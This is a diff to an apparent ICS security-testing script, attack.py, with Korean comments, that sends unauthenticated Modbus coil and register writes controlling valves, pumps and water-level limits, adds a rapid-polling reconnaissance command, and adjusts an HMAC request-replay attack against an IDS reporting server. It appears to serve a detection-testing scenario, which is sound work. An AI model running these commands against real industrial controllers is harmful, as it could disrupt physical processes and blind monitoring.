@@ -6,6 +6,7 @@
   attack.py read HOST                      Modbus 읽기 (수위 · 모터 · 상태 비트 · 코일 · 설정값)
   attack.py write-coil HOST ADDR 0|1       무인증 코일 쓰기 (FC05)   코일 0 밸브 · 1 펌프 · 2 수동 모드
   attack.py write-reg HOST ADDR VALUE      무인증 홀딩 레지스터 쓰기 (FC06)   0 수위 상한 · 1 수위 하한
+  attack.py poll HOST N                    입력 레지스터를 N 번 빠르게 읽는다 (비정상 폴링 · 정찰 감시 흉내)
   attack.py replay SERVER SITE TOKEN SECRET   '가로챈' 서명 요청을 그대로 두 번 보낸다 (재전송 공격)
 결과는 한 줄 JSON 으로 출력한다 (시나리오 실행기가 읽는다).
 """
@@ -66,10 +67,17 @@ def main():
     elif cmd == "write-reg":
         r = modbus(a[0]).write_register(int(a[1]), int(a[2]), slave=1)
         out(ok=not r.isError(), response=str(r)[:80])
+    elif cmd == "poll":
+        c, t0, ok = modbus(a[0]), time.time(), 0
+        for _ in range(int(a[1])):
+            ok += not c.read_input_registers(0, 5, slave=1).isError()
+        out(ok=ok > 0, reads=ok, seconds=round(time.time() - t0, 2))
     elif cmd == "replay":
         server, site, token, secret = a
         body = json.dumps({"events": [{"t": 0, "type": "FAIL", "detail": "1/5 in 60s"}]}).encode()
-        ts, seq = int(time.time()), int(time.time() * 1000) + 5_000_000
+        # 일련번호는 '지금'보다 조금만 앞으로 (+2초). 예전 +5,000,000(약 83분)은 실제 IDS 장치의 다음 83분 보고를 전부
+        # 재전송(409)으로 거부되게 만들었다 - E2 뒤에 도는 시험 · 수동 확인이 조용히 깨짐 (2026-12-08 발견)
+        ts, seq = int(time.time()), int(time.time() * 1000) + 2_000
         sig = hmac.new(secret.encode(), f"{ts}\n{seq}\n".encode() + body, hashlib.sha256).hexdigest()
         codes = []
         for _ in range(2):                                       # 같은 요청을 그대로 두 번
